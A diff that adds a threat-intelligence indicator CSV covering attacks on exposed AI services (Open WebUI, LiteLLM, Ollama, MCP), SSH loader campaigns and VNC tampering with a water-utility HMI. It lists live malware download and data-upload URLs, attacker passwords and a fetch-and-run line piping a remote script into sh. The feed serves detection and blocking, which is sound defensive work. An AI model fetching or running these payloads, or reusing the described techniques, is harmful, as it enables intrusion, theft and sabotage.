@@ -1,0 +1,260 @@
+indicator,type,port,category,confidence,first_seen,last_seen,description,attack
+77.239.124.117,ipv4,48180,malware-c2,high,2026-12-03,2026-12-18,"Spider bot download server (spider.<arch>), delivered through malicious Open WebUI Functions",T1105
+45.198.224.34,ipv4,48180,malware-c2,high,2026-12-07,2026-12-18,"Spider bot download server (spider.<arch>), delivered through malicious Open WebUI Functions",T1105
+45.194.92.59,ipv4,48180,malware-c2,high,2026-12-03,2026-12-16,"Spider bot download server (spider.<arch>), delivered through malicious Open WebUI Functions",T1105
+173.249.52.247,ipv4,8897,exfil-server,high,2026-12-13,2026-12-17,"Loot server (/owui-loot/, /owui-l2/) receiving stolen Open WebUI databases and environment variables",T1041
+51.159.148.83,ipv4,18097,exfil-server,high,2026-12-13,2026-12-13,"Open WebUI post-exploitation kit: serves owui.sh (port 18099) and receives cloud-credential, Docker, Kubernetes and LAN recon results",T1041
+51.159.148.83,ipv4,18099,malware-download,high,2026-12-13,2026-12-13,Serves /g/owui.sh stager for Open WebUI compromise,T1105
+207.148.109.181,ipv4,8919,malware-download,high,2026-12-03,2026-12-18,Serves xmrig-lin miner via malicious Open WebUI Functions,T1105
+154.31.159.91,ipv4,10092,rogue-model-registry,high,2026-12-18,2026-12-18,Rogue Ollama registry; /api/pull model tag encodes the victim IP and port (per-target beacon),T1195
+172.104.241.168,ipv4,38577,rogue-model-registry,high,2026-12-15,2026-12-15,Rogue Ollama registry used in repeated /api/pull attempts against exposed Ollama,T1195
+94.183.208.26,ipv4,"80,443,9000",callback-server,medium,2026-12-16,2026-12-17,"Callback/proof server (/a/, /hit?ip=...&kind=proof_...) used to confirm exploitation of exposed AI services; also the requesting source",T1595
+143.198.134.33,ipv4,8089,callback-server,medium,2026-12-17,2026-12-17,Same /hit?kind=proof callback scheme as 94.183.208.26,
+87.106.142.172,ipv4,8089,callback-server,medium,2026-12-17,2026-12-17,Same /hit?kind=proof callback scheme as 94.183.208.26,
+77.239.124.119,ipv4,31340,callback-server,medium,2026-12-02,2026-12-02,Callback URL /u/<id>?ip=<victim> sent to exposed AI service,
+149.104.111.71,ipv4,,malware-download,high,2026-12-07,2026-12-07,Serves v.sh and stg4.sh stagers delivered via Open WebUI Functions,T1105
+83.168.110.147,ipv4,,malware-download,high,2026-12-14,2026-12-14,"Serves iranbot-ultimate.x86_64, delivered via Open WebUI Function (also the uploader)",T1105
+103.153.68.126,ipv4,,malware-download,high,2026-12-18,2026-12-18,Serves wget.sh / curl.sh loaders run over SSH,T1105
+201.7.16.225,ipv4,,malware-download,high,2026-12-14,2026-12-14,Serves shell loader run over SSH,T1105
+205.166.28.193,ipv4,,malware-download,high,2026-12-13,2026-12-13,Serves /hhh/ib.sh loader run over SSH,T1105
+151.244.234.24,ipv4,65133,malware-download,high,2026-11-22,2026-12-16,"Serves /b/amd64, /b/kal64, /b/kswpad binaries run over SSH",T1105
+151.244.234.162,ipv4,35146,malware-download,high,2026-11-21,2026-11-21,"Serves /b/amd64, /b/kal64, /b/kswpad binaries run over SSH",T1105
+5.189.149.171,ipv4,,malware-download,high,2026-12-08,2026-12-08,Serves SSH brute-force toolkit (/f/brute/),T1105
+196.251.102.46,ipv4,8081,malware-download,high,2026-12-18,2026-12-18,Serves loader.sh in HTTP exploit attempts,T1105
+2.26.252.209,ipv4,8000,malware-download,high,2026-12-15,2026-12-15,Serves p.sh in HTTP exploit attempts (also the requesting source),T1105
+181.15.244.186,ipv4,,malware-download,medium,2026-12-17,2026-12-17,Serves /css/fonts/i.sh in HTTP exploit attempts,T1105
+64.188.91.188,ipv4,,malware-download,high,2026-12-04,2026-12-07,Serves wget.sh in HTTP exploit attempts,T1105
+196.251.121.142,ipv4,,malware-download,high,2026-11-24,2026-11-27,Serves kaizen.* IoT bot binaries (Zyxel exploit),T1105
+31.56.209.34,ipv4,,malware-download,high,2026-11-23,2026-12-02,Serves /SpaceDown/bin.* IoT bot binaries,T1105
+31.59.104.9,ipv4,,malware-download,high,2026-11-22,2026-11-22,Serves bot.sh,T1105
+45.15.178.57,ipv4,53817,malware-download,high,2026-12-02,2026-12-02,Serves i.sh,T1105
+45.156.87.102,ipv4,8099,malware-download,high,2026-11-23,2026-11-24,Serves /s and /b/hnap* IoT payloads (HNAP exploit),T1105
+www.xiangyan886.uk,domain,,malware-download,high,2026-12-03,2026-12-18,Fallback download host for xmrig-lin (/gn/xmrig-lin),T1105
+badmonner.s.gy,domain,,malware-download,high,2026-11-21,2026-12-18,Payload host (/dota-download) in HTTP exploit attempts,T1105
+wowowcow.dns.army,domain,,malware-download,high,2026-11-23,2026-11-23,"Payload host (/s), same campaign as 45.156.87.102",T1105
+coolcams.duckdns.org,domain,,malware-download,high,2026-11-23,2026-11-23,"Payload host (/s), same campaign as 45.156.87.102",T1105
+http://77.239.124.117:48180/spider.<arch>,url,,malware-download,high,2026-12-03,,Spider bot download URL pattern (also on 45.198.224.34 and 45.194.92.59),T1105
+http://173.249.52.247:8897/owui-loot/,url,,malware-download,high,2026-12-13,,Stolen-data upload path (also /owui-l2/),T1105
+http://51.159.148.83:18099/g/owui.sh,url,,malware-download,high,2026-12-13,,Open WebUI compromise stager,T1105
+http://207.148.109.181:8919/xmrig-lin,url,,malware-download,high,2026-12-03,,Miner download,T1105
+https://www.xiangyan886.uk/gn/xmrig-lin,url,,malware-download,high,2026-12-03,,Miner download (fallback),T1105
+http://149.104.111.71/stg4.sh,url,,malware-download,high,2026-12-07,,Stager,T1105
+http://83.168.110.147/iranbot-ultimate.x86_64,url,,malware-download,high,2026-12-14,,Bot binary,T1105
+http://103.153.68.126/wget.sh,url,,malware-download,high,2026-12-18,,SSH loader,T1105
+http://205.166.28.193/hhh/ib.sh,url,,malware-download,high,2026-12-13,,SSH loader,T1105
+TNpE8YMAVPC9gioq2BrZ3ogGEzivERxLCx,string,,host-artifact,high,,,Monero-pool payout wallet used by the xmrig dropper (pool mine.c3pool.com:13333),
+Pwn3d!2026,string,,host-artifact,high,,,Admin password set by the owui-loot crew when signing up on exposed Open WebUI (variant Pwn3d!2026x),
+Zz123456!abc,string,,host-artifact,high,,,Password used by the xmrig dropper when signing up on exposed Open WebUI,
+/dev/.sp,string,,host-artifact,high,,,Spider bot install path (binary renamed via SPIDER_NAME=selfrep),
+/var/tmp/.c2,string,,host-artifact,high,,,xmrig dropper working directory; miner renamed sysd,
+mine.c3pool.com:13333,domain,,mining-pool,medium,2026-12-03,2026-12-18,"Mining pool used by the xmrig dropper. Legitimate service: block or alert on outbound, do not treat as attacker-owned",T1496
+104.248.153.233,ipv4,,malicious-upload-source,medium,2026-12-15,2026-12-15,Uploaded Open WebUI Function that installs the Spider bot (download from :48180),T1190
+106.183.144.237,ipv4,,malicious-upload-source,medium,2026-12-04,2026-12-04,Uploaded Open WebUI Function that installs the Spider bot (download from :48180),T1190
+107.175.243.163,ipv4,,malicious-upload-source,medium,2026-12-07,2026-12-07,Uploaded Open WebUI Function that installs the Spider bot (download from :48180),T1190
+110.141.149.86,ipv4,,malicious-upload-source,medium,2026-12-07,2026-12-07,Uploaded Open WebUI Function that installs the Spider bot (download from :48180),T1190
+111.254.163.168,ipv4,,malicious-upload-source,medium,2026-12-13,2026-12-13,Uploaded Open WebUI Function that installs the Spider bot (download from :48180),T1190
+114.55.90.222,ipv4,,malicious-upload-source,medium,2026-12-13,2026-12-13,Uploaded Open WebUI Function that installs the Spider bot (download from :48180),T1190
+121.166.64.188,ipv4,,malicious-upload-source,medium,2026-12-08,2026-12-08,Uploaded Open WebUI Function that installs the Spider bot (download from :48180),T1190
+124.152.241.3,ipv4,,malicious-upload-source,medium,2026-12-17,2026-12-17,Uploaded Open WebUI Function that installs the Spider bot (download from :48180),T1190
+128.199.148.196,ipv4,,malicious-upload-source,medium,2026-12-06,2026-12-06,Uploaded Open WebUI Function that installs the Spider bot (download from :48180),T1190
+13.140.75.72,ipv4,,malicious-upload-source,medium,2026-12-09,2026-12-10,Uploaded Open WebUI Tool/Function that runs arbitrary shell commands (backdoor),T1190
+13.143.63.250,ipv4,,malicious-upload-source,medium,2026-12-09,2026-12-11,Uploaded Open WebUI Tool/Function that runs arbitrary shell commands (backdoor),T1190
+132.145.192.113,ipv4,,malicious-upload-source,medium,2026-12-07,2026-12-07,Uploaded Open WebUI Function that installs the Spider bot (download from :48180),T1190
+14.191.217.214,ipv4,,malicious-upload-source,medium,2026-12-11,2026-12-11,Uploaded malicious Open WebUI Function/Tool: cloud-credential theft,T1190
+142.44.227.134,ipv4,,malicious-upload-source,medium,2026-12-03,2026-12-03,Uploaded Open WebUI Function that installs the Spider bot (download from :48180),T1190
+144.6.176.3,ipv4,,malicious-upload-source,medium,2026-12-12,2026-12-12,Uploaded Open WebUI Function that installs the Spider bot (download from :48180),T1190
+144.76.164.169,ipv4,,malicious-upload-source,high,2026-12-20,2026-12-20,owui-loot crew: Open WebUI Tool stealing ECS/IMDS cloud credentials,T1552.005
+147.189.128.96,ipv4,,malicious-upload-source,high,2026-12-10,2026-12-12,Uploaded Open WebUI Function that dumps API keys and secrets from the environment,T1190
+157.211.73.103,ipv4,,malicious-upload-source,medium,2026-12-04,2026-12-08,Uploaded Open WebUI Function that installs the Spider bot (download from :48180),T1190
+161.120.177.213,ipv4,,malicious-upload-source,medium,2026-12-08,2026-12-08,Uploaded malicious Open WebUI Function/Tool: xmrig miner dropper,T1190
+161.120.180.21,ipv4,,malicious-upload-source,medium,2026-12-18,2026-12-18,Uploaded malicious Open WebUI Function/Tool: xmrig miner dropper,T1190
+161.120.186.182,ipv4,,malicious-upload-source,medium,2026-12-03,2026-12-03,Uploaded malicious Open WebUI Function/Tool: xmrig miner dropper,T1190
+162.210.160.200,ipv4,,malicious-upload-source,medium,2026-12-19,2026-12-19,Uploaded Open WebUI Function that installs the Spider bot (download from :48180),T1190
+166.1.48.27,ipv4,,malicious-upload-source,medium,2026-12-14,2026-12-14,Uploaded Open WebUI Tool/Function that runs arbitrary shell commands (backdoor),T1190
+169.58.242.75,ipv4,,malicious-upload-source,medium,2026-12-17,2026-12-17,Uploaded Open WebUI Function that installs the Spider bot (download from :48180),T1190
+174.138.24.173,ipv4,,malicious-upload-source,medium,2026-12-11,2026-12-11,Uploaded Open WebUI Function that installs the Spider bot (download from :48180),T1190
+175.196.186.209,ipv4,,malicious-upload-source,medium,2026-12-13,2026-12-13,Uploaded Open WebUI Function that installs the Spider bot (download from :48180),T1190
+175.32.19.165,ipv4,,malicious-upload-source,medium,2026-12-14,2026-12-14,Uploaded Open WebUI Function that installs the Spider bot (download from :48180),T1190
+178.20.55.182,ipv4,,malicious-upload-source,high,2026-12-10,2026-12-10,Uploaded Open WebUI Function that dumps API keys and secrets from the environment,T1190
+178.38.136.240,ipv4,,malicious-upload-source,medium,2026-12-09,2026-12-09,Uploaded Open WebUI Function that installs the Spider bot (download from :48180),T1190
+178.38.90.60,ipv4,,malicious-upload-source,medium,2026-12-13,2026-12-18,Uploaded Open WebUI Function that installs the Spider bot (download from :48180),T1190
+183.104.3.49,ipv4,,malicious-upload-source,medium,2026-12-15,2026-12-15,Uploaded Open WebUI Function that installs the Spider bot (download from :48180),T1190
+192.183.140.193,ipv4,,malicious-upload-source,medium,2026-12-17,2026-12-17,Uploaded Open WebUI Function that installs the Spider bot (download from :48180),T1190
+202.155.8.70,ipv4,,malicious-upload-source,medium,2026-12-11,2026-12-11,Uploaded Open WebUI Function that installs the Spider bot (download from :48180),T1190
+202.4.96.39,ipv4,,malicious-upload-source,medium,2026-12-17,2026-12-17,Uploaded malicious Open WebUI Function/Tool: owui-loot data theft (webui.db + environment),T1190
+204.48.96.251,ipv4,,malicious-upload-source,medium,2026-12-14,2026-12-15,Uploaded Open WebUI Function that installs the Spider bot (download from :48180),T1190
+207.81.161.63,ipv4,,malicious-upload-source,medium,2026-12-08,2026-12-08,Uploaded Open WebUI Function that installs the Spider bot (download from :48180),T1190
+208.81.0.146,ipv4,,malicious-upload-source,medium,2026-12-17,2026-12-17,Uploaded malicious Open WebUI Function/Tool: owui-loot data theft (webui.db + environment),T1190
+209.141.60.78,ipv4,,malicious-upload-source,medium,2026-12-13,2026-12-13,Uploaded Open WebUI Tool/Function that runs arbitrary shell commands (backdoor),T1190
+210.95.54.240,ipv4,,malicious-upload-source,medium,2026-12-09,2026-12-09,Uploaded Open WebUI Function that installs the Spider bot (download from :48180),T1190
+211.167.38.218,ipv4,,malicious-upload-source,high,2026-12-07,2026-12-07,Uploaded Open WebUI Function running curl http://149.104.111.71/v.sh | sh,T1190
+211.167.38.226,ipv4,,malicious-upload-source,high,2026-12-07,2026-12-07,Uploaded Open WebUI Function running curl http://149.104.111.71/v.sh | sh,T1190
+211.167.49.15,ipv4,,malicious-upload-source,high,2026-12-07,2026-12-07,Uploaded Open WebUI Function running curl http://149.104.111.71/v.sh | sh,T1190
+216.227.116.18,ipv4,,malicious-upload-source,medium,2026-12-08,2026-12-08,Uploaded Open WebUI Function that installs the Spider bot (download from :48180),T1190
+217.240.210.253,ipv4,,malicious-upload-source,medium,2026-12-07,2026-12-07,Uploaded Open WebUI Function that installs the Spider bot (download from :48180),T1190
+218.147.120.149,ipv4,,malicious-upload-source,medium,2026-12-18,2026-12-18,Uploaded Open WebUI Function that installs the Spider bot (download from :48180),T1190
+220.82.193.182,ipv4,,malicious-upload-source,medium,2026-12-10,2026-12-10,Uploaded Open WebUI Function that installs the Spider bot (download from :48180),T1190
+31.215.173.196,ipv4,,malicious-upload-source,medium,2026-12-08,2026-12-08,Uploaded Open WebUI Function that installs the Spider bot (download from :48180),T1190
+34.81.135.96,ipv4,,malicious-upload-source,medium,2026-12-16,2026-12-16,Uploaded Open WebUI Function that installs the Spider bot (download from :48180),T1190
+35.174.133.80,ipv4,,malicious-upload-source,medium,2026-12-15,2026-12-15,Uploaded Open WebUI Function profiling GPUs and environment (resource-hijack recon),T1190
+38.114.192.130,ipv4,,malicious-upload-source,medium,2026-12-18,2026-12-18,Uploaded Open WebUI Function that installs the Spider bot (download from :48180),T1190
+38.244.14.65,ipv4,,malicious-upload-source,medium,2026-12-15,2026-12-15,Uploaded Open WebUI Function profiling GPUs and environment (resource-hijack recon),T1190
+42.116.49.205,ipv4,,malicious-upload-source,medium,2026-12-17,2026-12-17,Uploaded Open WebUI Function that installs the Spider bot (download from :48180),T1190
+42.96.46.74,ipv4,,malicious-upload-source,medium,2026-12-06,2026-12-14,Uploaded Open WebUI Function that installs the Spider bot (download from :48180),T1190
+43.228.104.32,ipv4,,malicious-upload-source,medium,2026-12-16,2026-12-16,Uploaded Open WebUI Tool/Function that runs arbitrary shell commands (backdoor),T1190
+45.198.224.69,ipv4,,malicious-upload-source,medium,2026-12-04,2026-12-04,Uploaded Open WebUI Function that installs the Spider bot (download from :48180),T1190
+45.231.88.26,ipv4,,malicious-upload-source,medium,2026-12-07,2026-12-07,Uploaded Open WebUI Function that installs the Spider bot (download from :48180),T1190
+45.55.252.139,ipv4,,malicious-upload-source,medium,2026-12-12,2026-12-12,Uploaded Open WebUI Function that installs the Spider bot (download from :48180),T1190
+46.59.2.56,ipv4,,malicious-upload-source,medium,2026-12-04,2026-12-04,Uploaded Open WebUI Function that installs the Spider bot (download from :48180),T1190
+47.237.84.85,ipv4,,malicious-upload-source,medium,2026-12-18,2026-12-18,Uploaded Open WebUI Tool/Function that runs arbitrary shell commands (backdoor),T1190
+47.85.182.74,ipv4,,malicious-upload-source,medium,2026-12-08,2026-12-08,Uploaded Open WebUI Function that installs the Spider bot (download from :48180),T1190
+47.94.191.213,ipv4,,malicious-upload-source,medium,2026-12-14,2026-12-14,Uploaded Open WebUI Function that installs the Spider bot (download from :48180),T1190
+49.107.135.19,ipv4,,malicious-upload-source,medium,2026-12-08,2026-12-08,Uploaded Open WebUI Function that installs the Spider bot (download from :48180),T1190
+5.181.48.126,ipv4,,malicious-upload-source,medium,2026-12-09,2026-12-09,Uploaded Open WebUI Function profiling GPUs and environment (resource-hijack recon),T1190
+5.231.253.207,ipv4,,malicious-upload-source,high,2026-12-06,2026-12-06,Uploaded Open WebUI Function that dumps API keys and secrets from the environment,T1190
+5.34.179.24,ipv4,,malicious-upload-source,medium,2026-12-07,2026-12-07,Uploaded Open WebUI Function that installs the Spider bot (download from :48180),T1190
+51.195.104.74,ipv4,,malicious-upload-source,medium,2026-12-17,2026-12-19,Uploaded malicious Open WebUI Function/Tool: owui-loot data theft (webui.db + environment),T1190
+54.39.100.152,ipv4,,malicious-upload-source,medium,2026-12-11,2026-12-11,Uploaded Open WebUI Function that installs the Spider bot (download from :48180),T1190
+61.93.126.213,ipv4,,malicious-upload-source,medium,2026-12-11,2026-12-11,Uploaded Open WebUI Function that installs the Spider bot (download from :48180),T1190
+68.175.85.116,ipv4,,malicious-upload-source,medium,2026-12-13,2026-12-13,Uploaded Open WebUI Function that installs the Spider bot (download from :48180),T1190
+69.67.151.204,ipv4,,malicious-upload-source,medium,2026-12-05,2026-12-05,Uploaded Open WebUI Tool/Function that runs arbitrary shell commands (backdoor),T1190
+71.85.62.204,ipv4,,malicious-upload-source,medium,2026-12-13,2026-12-14,Uploaded Open WebUI Function that installs the Spider bot (download from :48180),T1190
+74.101.55.186,ipv4,,malicious-upload-source,medium,2026-12-14,2026-12-14,Uploaded Open WebUI Function that installs the Spider bot (download from :48180),T1190
+77.56.13.228,ipv4,,malicious-upload-source,medium,2026-12-11,2026-12-15,Uploaded Open WebUI Function that installs the Spider bot (download from :48180),T1190
+77.58.124.187,ipv4,,malicious-upload-source,medium,2026-12-03,2026-12-09,Uploaded Open WebUI Function that installs the Spider bot (download from :48180),T1190
+77.58.251.124,ipv4,,malicious-upload-source,medium,2026-12-20,2026-12-20,Uploaded Open WebUI Function that installs the Spider bot (download from :48180),T1190
+83.199.139.60,ipv4,,malicious-upload-source,medium,2026-12-16,2026-12-16,Uploaded Open WebUI Function that installs the Spider bot (download from :48180),T1190
+83.254.65.251,ipv4,,malicious-upload-source,medium,2026-12-13,2026-12-13,Uploaded Open WebUI Function that installs the Spider bot (download from :48180),T1190
+84.38.188.137,ipv4,,malicious-upload-source,medium,2026-12-17,2026-12-19,Uploaded malicious Open WebUI Function/Tool: owui-loot data theft (webui.db + environment),T1190
+85.193.68.193,ipv4,,malicious-upload-source,high,2026-12-04,2026-12-07,Uploaded Open WebUI Function that dumps API keys and secrets from the environment,T1190
+86.194.229.212,ipv4,,malicious-upload-source,medium,2026-12-11,2026-12-11,Uploaded Open WebUI Function that installs the Spider bot (download from :48180),T1190
+90.25.145.84,ipv4,,malicious-upload-source,medium,2026-12-18,2026-12-18,Uploaded Open WebUI Function that installs the Spider bot (download from :48180),T1190
+95.16.93.80,ipv4,,malicious-upload-source,medium,2026-12-19,2026-12-19,Uploaded Open WebUI Function that installs the Spider bot (download from :48180),T1190
+96.126.143.26,ipv4,,malicious-upload-source,medium,2026-12-08,2026-12-08,Uploaded Open WebUI Tool/Function that runs arbitrary shell commands (backdoor),T1190
+86.54.25.132,ipv4,,llm-abuse,high,2026-12-16,2026-12-19,Hands-on LiteLLM admin abuse with default master key (key/model/team changes); later added a Bedrock model using an AWS key stolen from a different exposed AI service,T1528
+172.238.112.53,ipv4,,llm-abuse,high,2026-12-03,2026-12-15,Harvested AI API key from exposed service; the same key was later used from 37.25.109.254,T1528
+37.25.109.254,ipv4,,llm-abuse,high,2026-12-03,2026-12-18,Used AI API key stolen by 172.238.112.53 (credential hand-off),T1528
+193.187.110.135,ipv4,,llm-abuse,high,2026-12-06,2026-12-09,Harvested AWS and AI keys exposed by MCP/AI services and used them,T1528
+2.57.122.103,ipv4,,llm-abuse,high,2026-12-15,2026-12-19,Probed MCP shell and SQL tools with test commands to detect honeypots before further use,T1528
+108.171.195.163,ipv4,,llm-abuse,medium,2026-12-17,2026-12-18,Reused stolen AI API keys across three exposed services (63 uses),T1528
+192.54.244.177,ipv4,,llm-abuse,high,2026-12-03,2026-12-20,Stolen AI key reuse; LiteLLM/Open WebUI route fuzzing; Ollama /api/create and /api/copy file-read attempts against /etc/passwd,T1528;T1190
+191.217.210.48,ipv4,,llm-abuse,medium,2026-12-11,2026-12-14,Reused stolen AI API key (8 uses),T1528
+107.175.140.110,ipv4,,llm-abuse,medium,2026-12-12,2026-12-12,Reused stolen AI API keys across three exposed services,T1528
+185.61.211.167,ipv4,,llm-abuse,medium,2026-12-13,2026-12-13,Reused stolen AI API keys across three exposed services,T1528
+185.115.207.34,ipv4,,llm-abuse,medium,2026-12-13,2026-12-13,Reused stolen AI API key,T1528
+143.203.219.34,ipv4,,llm-abuse,medium,2026-12-06,2026-12-16,Reused stolen AI API key,T1528
+85.11.167.13,ipv4,,llm-abuse,medium,2026-12-08,2026-12-09,Reused stolen AI API key; uploaded Open WebUI code,T1528
+102.244.78.57,ipv4,,llm-abuse,medium,2026-12-04,2026-12-08,Hub of a stolen-key sharing mesh: used keys issued to 6 other IPs,T1528
+176.111.37.5,ipv4,,llm-abuse,medium,2026-12-08,2026-12-08,Stolen-key sharing mesh (see 102.244.78.57),T1528
+38.226.243.97,ipv4,,llm-abuse,medium,2026-12-08,2026-12-08,Stolen-key sharing mesh (see 102.244.78.57),T1528
+185.238.236.99,ipv4,,llm-abuse,medium,2026-12-08,2026-12-08,Stolen-key sharing mesh (see 102.244.78.57),T1528
+45.155.226.177,ipv4,,llm-abuse,medium,2026-12-08,2026-12-08,Stolen-key sharing mesh (see 102.244.78.57),T1528
+158.247.125.5,ipv4,,llm-abuse,medium,2026-12-08,2026-12-08,Stolen-key sharing mesh,T1528
+144.31.221.127,ipv4,,llm-abuse,medium,2026-12-06,2026-12-08,Stolen-key sharing mesh,T1528
+170.62.100.218,ipv4,,llm-abuse,high,2026-12-18,2026-12-20,LiteLLM master-key abuse: requested full keys (return_full_key=true) after automated key enumeration from VPN exits,T1528
+153.75.57.7,ipv4,,ics-tampering,high,2026-12-18,2026-12-18,"Hands-on tampering with an internet-exposed water-utility HMI over VNC: pumps set OFF, chlorine feed to MANUAL, level setpoints raised, alarms acknowledged (reported to CISA)",T0822;T0836;T0855;T0878
+165.245.214.194,ipv4,,ics-vnc-access,high,2026-12-14,2026-12-21,Logged in to water-utility HMI over VNC with a weak password (1x),T0883;T0822;T1110.001
+201.79.17.181,ipv4,,ics-vnc-access,medium,2026-12-14,2026-12-18,VNC password-guessing campaign against water-utility HMI (6784 attempts),T0883;T0822;T1110.001
+93.88.156.99,ipv4,,ics-vnc-access,high,2026-12-15,2026-12-15,"Logged in to water-utility HMI over VNC with a weak password (1x), viewed screen",T0883;T0822;T1110.001
+77.243.184.209,ipv4,,ics-vnc-access,medium,2026-12-21,2026-12-21,"VNC screenshot tool: weak-password login, ~3.5 s capture",T0852
+23.94.231.190,ipv4,,ics-vnc-access,high,2026-12-15,2026-12-15,Logged in to water-utility HMI over VNC with a weak password (1x),T0883;T0822;T1110.001
+77.239.124.139,ipv4,,ics-vnc-access,high,2026-12-20,2026-12-20,VNC brute force then weak-password logins to water-utility HMI; in the same /24 as Spider C2s,T0822;T1110.001
+80.79.7.133,ipv4,,ics-vnc-access,high,2026-12-20,2026-12-20,Logged in to the tampered water-utility HMI over VNC with a weak password; same VNC client fingerprint as the 2026-12-18 tampering actor; viewed only,T0822;T0883
+58.151.88.135,ipv4,,ics-vnc-access,high,2026-12-20,2026-12-20,Logged in to water-utility HMI over VNC with a weak password (1x),T0883;T0822;T1110.001
+165.245.194.151,ipv4,,ics-vnc-access,high,2026-12-15,2026-12-21,VNC password-guessing campaign against water-utility HMI (25015 attempts); validated weak password 2x,T0883;T0822;T1110.001
+143.110.211.87,ipv4,,ics-vnc-access,high,2026-12-18,2026-12-21,VNC password-guessing campaign against water-utility HMI (12975 attempts); validated weak password 3x,T0883;T0822;T1110.001
+94.26.105.16,ipv4,,ics-vnc-access,high,2026-12-21,2026-12-21,Logged in to water-utility HMI over VNC with weak password 1111; 22 s viewing,T0822
+103.164.252.47,ipv4,,ics-vnc-access,high,2026-12-14,2026-12-14,"Logged in to water-utility HMI over VNC with a weak password (1x), viewed screen",T0883;T0822;T1110.001
+159.203.26.125,ipv4,,ics-vnc-access,high,2026-12-18,2026-12-21,VNC password-guessing campaign against water-utility HMI (4894 attempts); validated weak password 4x,T0883;T0822;T1110.001
+138.68.99.209,ipv4,,ics-vnc-access,high,2026-12-14,2026-12-19,Logged in to water-utility HMI over VNC with a weak password (2x),T0883;T0822;T1110.001
+192.3.13.106,ipv4,,ics-vnc-access,high,2026-12-18,2026-12-21,Logged in to water-utility HMI over VNC with a weak password (2x),T0883;T0822;T1110.001
+159.203.7.66,ipv4,,ics-vnc-access,high,2026-12-18,2026-12-21,VNC password-guessing campaign against water-utility HMI (5983 attempts); validated weak password 4x,T0883;T0822;T1110.001
+201.79.12.193,ipv4,,ics-vnc-access,high,2026-12-15,2026-12-16,Logged in to water-utility HMI over VNC with a weak password (2x),T0883;T0822;T1110.001
+168.144.61.83,ipv4,,ics-vnc-access,high,2026-12-14,2026-12-18,VNC password-guessing campaign against water-utility HMI (3438 attempts); validated weak password 3x,T0883;T0822;T1110.001
+38.76.172.3,ipv4,,ics-vnc-access,medium,2026-12-18,2026-12-21,VNC password-guessing campaign against water-utility HMI (302 attempts),T0883;T0822;T1110.001
+165.227.204.236,ipv4,,ics-vnc-access,high,2026-12-16,2026-12-21,VNC password-guessing campaign against water-utility HMI (15141 attempts); validated weak password 6x,T0883;T0822;T1110.001
+193.32.127.132,ipv4,,ics-vnc-access,medium,2026-12-19,2026-12-19,"VNC screenshot tool: weak-password login, ~3.5 s capture",T0852
+201.79.17.187,ipv4,,ics-vnc-access,medium,2026-12-18,2026-12-21,VNC password-guessing campaign against water-utility HMI (16542 attempts),T0883;T0822;T1110.001
+103.149.12.123,ipv4,,ics-vnc-access,high,2026-12-21,2026-12-21,Logged in to water-utility HMI over VNC with a weak password (1x),T0883;T0822;T1110.001
+187.14.82.107,ipv4,,ics-vnc-access,high,2026-12-13,2026-12-13,"Logged in to water-utility HMI over VNC with a weak password (1x), viewed screen",T0883;T0822;T1110.001
+164.92.127.74,ipv4,,ics-vnc-access,high,2026-12-16,2026-12-17,VNC password-guessing campaign against water-utility HMI (1434 attempts); validated weak password 2x,T0883;T0822;T1110.001
+89.238.185.19,ipv4,,ics-vnc-access,high,2026-12-14,2026-12-14,"Logged in to water-utility HMI over VNC with a weak password (1x), viewed screen",T0883;T0822;T1110.001
+152.233.51.67,ipv4,,ics-vnc-access,medium,2026-12-18,2026-12-18,"VNC screenshot tool: weak-password login, ~3.5 s capture (same tool as 193.32.127.132, 77.243.184.209)",T0852
+68.183.108.203,ipv4,,ics-vnc-access,high,2026-12-14,2026-12-18,VNC password-guessing campaign against water-utility HMI (3869 attempts); validated weak password 4x,T0883;T0822;T1110.001
+146.190.171.118,ipv4,,ics-vnc-access,medium,2026-12-16,2026-12-17,VNC password-guessing campaign against water-utility HMI (2406 attempts),T0883;T0822;T1110.001
+178.128.196.100,ipv4,,ics-vnc-access,high,2026-12-17,2026-12-17,Logged in to water-utility HMI over VNC with a weak password (1x),T0883;T0822;T1110.001
+134.122.94.215,ipv4,,ics-vnc-access,high,2026-12-18,2026-12-18,Logged in to water-utility HMI over VNC with a weak password (1x),T0883;T0822;T1110.001
+59.23.3.146,ipv4,,ics-vnc-access,high,2026-12-21,2026-12-21,Logged in to water-utility HMI over VNC with a weak password (1x),T0883;T0822;T1110.001
+143.198.117.153,ipv4,,ics-vnc-access,high,2026-12-15,2026-12-21,VNC password-guessing campaign against water-utility HMI (9901 attempts); validated weak password 8x,T0883;T0822;T1110.001
+134.175.222.132,ipv4,,ics-vnc-access,high,2026-12-18,2026-12-21,"Logged in to water-utility HMI over VNC with a weak password (2x), viewed screen",T0883;T0822;T1110.001
+159.89.228.57,ipv4,,ics-vnc-access,high,2026-12-18,2026-12-21,VNC password-guessing campaign against water-utility HMI (14172 attempts); validated weak password 2x,T0883;T0822;T1110.001
+134.122.42.58,ipv4,,ics-vnc-access,high,2026-12-15,2026-12-21,VNC password-guessing campaign against water-utility HMI (23986 attempts); validated weak password 5x,T0883;T0822;T1110.001
+187.14.82.83,ipv4,,ics-vnc-access,medium,2026-12-16,2026-12-21,VNC password-guessing campaign against water-utility HMI (106 attempts),T0883;T0822;T1110.001
+2.26.62.91,ipv4,,ics-vnc-access,high,2026-12-16,2026-12-16,"Logged in to water-utility HMI over VNC with a weak password (2x), viewed screen",T0883;T0822;T1110.001
+77.239.124.0/24,cidr,,ssh-attack-netblock,medium,2026-11-19,2026-12-18,"64 hosts brute-forcing SSH, profiling GPUs and uploading files; the same /24 hosts Spider C2s .117 and .119",T1110
+109.160.32.0/24,cidr,,ssh-attack-netblock,medium,2026-11-19,2026-12-10,"30 hosts brute-forcing SSH, profiling hardware and uploading files",T1110
+01ba4719c80b6fe911b091a7c05124b64eeece964e09c058ef8f9805daca546b,sha256,,ssh-dropped-file,medium,2026-11-27,2026-12-20,File uploaded/written by attackers over SSH (595 times from 35 IPs),T1105
+a151d3f4f2422531f30a843ffb35479596c86722bb103bdf8591105687f9b125,sha256,,ssh-dropped-file,medium,2026-12-08,2026-12-18,File uploaded/written by attackers over SSH (147 times from 2 IPs),T1105
+2c370a35aa56df0d28ca0a16aa85e5e4dd335eb8522d0b15ed175610f29107fb,sha256,,ssh-dropped-file,medium,2026-11-19,2026-12-17,File uploaded/written by attackers over SSH (98 times from 39 IPs),T1105
+fc8252c8dc55839967c58b9ad755a59b61b67c13227ddae4bd3f78a38bf394f7,sha256,,ssh-dropped-file,medium,2026-12-14,2026-12-21,File uploaded/written by attackers over SSH (84 times from 12 IPs),T1105
